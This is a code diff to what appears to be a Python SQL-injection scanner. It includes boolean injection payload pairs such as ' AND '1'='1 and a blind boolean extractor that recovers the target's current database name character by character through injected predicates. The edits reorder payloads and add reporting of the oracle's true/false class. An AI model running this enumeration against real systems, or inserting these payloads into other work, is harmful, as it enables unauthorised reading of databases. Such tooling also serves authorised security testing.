@@ -83,11 +83,11 @@ def classify_parameter_context(name: str, value: str) -> SqlParameterContext:
 def _boolean_pairs(context: SqlParameterContext, dbms: str | None):
     if context.context == "numeric":
         pairs = [
-            ("numeric_and", " AND 1=1", " AND 1=2"),
-            # PHP applications commonly bind numeric-looking GET values inside
-            # quotes. Test the quoted string context as well instead of assuming
-            # the SQL expression is a bare number.
+            # Numeric-looking HTTP values are frequently interpolated into
+            # quoted SQL string literals by application code. Prefer that
+            # context first; retain numeric predicates as a fallback.
             ("single_quoted_string_boolean_pair", "' AND '1'='1", "' AND '1'='2"),
+            ("numeric_and", " AND 1=1", " AND 1=2"),
         ]
     elif context.context in {"single_quoted_string", "double_quoted_string"}:
         q = "'" if context.context == "single_quoted_string" else '"'
@@ -458,7 +458,7 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
 
     def record_response(
         technique: str, repetition: int, observation: ScannerObservation,
-        sent_value: str | None, *, notify_payload: bool,
+        sent_value: str | None, *, notify_payload: bool, notify_probe: bool = True,
     ) -> None:
         record = ensure_record(technique)
         record["requests"] += 1
@@ -468,7 +468,7 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
         outcome, failure_reason, _has_error = _probe_characteristics(
             observation, sent_value
         )
-        if probe_callback is not None:
+        if notify_probe and probe_callback is not None:
             probe_callback({
                 "phase": "probe",
                 "technique": technique,
@@ -1053,13 +1053,25 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
             if candidate_value is None:
                 raise ValueError("Boolean metadata request lost the selected parameter.")
             request_counter[0] += 1
-            return send(candidate_value, "enumeration", request_counter[0])
+            observed = request(candidate_url)
+            events.append({
+                "technique": "enumeration", "parameter": parameter,
+                "payload": candidate_value, "repetition": request_counter[0],
+                "status": observed.status_code, "duration_ms": observed.duration_ms,
+                "response_bytes": observed.response_bytes,
+            })
+            record_response(
+                "enumeration", request_counter[0], observed, candidate_value,
+                notify_payload=True, notify_probe=False,
+            )
+            return observed
 
         try:
             boolean_result = enumerate_boolean_current_database(
                 url, parameter, metadata_request, baseline=baseline,
                 boolean_true_suffix=boolean_true_suffix,
                 boolean_false_suffix=boolean_false_suffix,
+                probe_callback=probe_callback,
             )
             boolean_database_name = boolean_result.database_name
             profile_key = str(boolean_result.evidence[0].get("dbms_profile", ""))
@@ -1959,7 +1971,7 @@ def _mysql_boolean_scalar_extractor(
 def _generic_boolean_scalar_extractor(
     url: str, parameter: str, selected: str, context: SqlParameterContext,
     request: Callable[[str], ScannerObservation],
-    report: Callable[[str, int, ScannerObservation], None],
+    report: Callable[..., None],
     baseline: ScannerObservation, true_suffix: str, false_suffix: str,
     *, request_budget: int = 1200,
 ) -> tuple[Callable[[str], bool], Callable[[str, int, str, str], str]]:
@@ -1992,12 +2004,18 @@ def _generic_boolean_scalar_extractor(
         candidate = selected + suffix
         observed = request(_make_url(url, parameter, candidate))
         used += 1
-        report(candidate, used, observed)
         if observed.status_code != baseline.status_code or _body_has_sql_error(
             observed.body.decode("utf-8", errors="replace")
         ):
             raise ValueError("Boolean oracle did not pass fresh response verification.")
-        control_hashes.append(_digest(observed, selected, candidate))
+        control_digest = _digest(observed, selected, candidate)
+        control_hashes.append(control_digest)
+        # The true class is anchored to the unmodified baseline. False controls
+        # remain UNKNOWN until the duplicated false control establishes its class.
+        report(
+            candidate, used, observed,
+            "TRUE_CLASS" if control_digest == true_hash else "UNKNOWN_CLASS",
+        )
     if (
         control_hashes[0] != true_hash or control_hashes[1] != true_hash
         or control_hashes[2] != control_hashes[3] or control_hashes[2] == true_hash
@@ -2014,13 +2032,19 @@ def _generic_boolean_scalar_extractor(
             candidate = selected + build_predicate_suffix(predicate) + "-- "
             observed = request(_make_url(url, parameter, candidate))
             used += 1
-            report(candidate, used, observed)
             if observed.status_code != baseline.status_code or _body_has_sql_error(
                 observed.body.decode("utf-8", errors="replace")
             ):
+                report(candidate, used, observed, "UNKNOWN_CLASS")
                 raise ValueError("Boolean scalar predicate was rejected by the DBMS.")
             digest = _digest(observed, selected, candidate)
-            outcomes.append(True if digest == true_hash else False if digest == false_hash else None)
+            oracle_class = (
+                "TRUE_CLASS" if digest == true_hash
+                else "FALSE_CLASS" if digest == false_hash
+                else "UNKNOWN_CLASS"
+            )
+            report(candidate, used, observed, oracle_class)
+            outcomes.append(True if oracle_class == "TRUE_CLASS" else False if oracle_class == "FALSE_CLASS" else None)
         if outcomes[0] is None or outcomes[0] != outcomes[1]:
             raise ValueError("Boolean scalar predicate was not repeatable.")
         return bool(outcomes[0])
@@ -2048,7 +2072,9 @@ def _generic_boolean_scalar_extractor(
                     lo = middle + 1
                 else:
                     hi = middle
-            if predicate_twice(f"{char_expr}<32") or predicate_twice(f"{char_expr}>126"):
+            # One repeatable range predicate replaces two separate boundary
+            # checks without weakening the printable-ASCII validation.
+            if predicate_twice(f"({char_expr}<32 OR {char_expr}>126)"):
                 raise ValueError("Boolean metadata contained unsupported non-printable characters.")
             output.append(chr(lo))
         return "".join(output)
@@ -2069,7 +2095,10 @@ def enumerate_boolean_current_database(
         raise ValueError("Selected parameter is absent from URL.")
     context = classify_parameter_context(parameter, selected)
 
-    def report(value: str, repetition: int, observation: ScannerObservation) -> None:
+    def report(
+        value: str, repetition: int, observation: ScannerObservation,
+        oracle_class: str = "UNKNOWN_CLASS",
+    ) -> None:
         if probe_callback is not None:
             outcome, failure_reason, _has_error = _probe_characteristics(observation, value)
             probe_callback({
@@ -2077,6 +2106,7 @@ def enumerate_boolean_current_database(
                 "status": observation.status_code, "duration_ms": observation.duration_ms,
                 "response_bytes": observation.response_bytes, "outcome": outcome,
                 "failure_reason": failure_reason[:240],
+                "oracle_class": oracle_class,
             })
 
     if (isinstance(request_budget, bool) or not isinstance(request_budget, int)
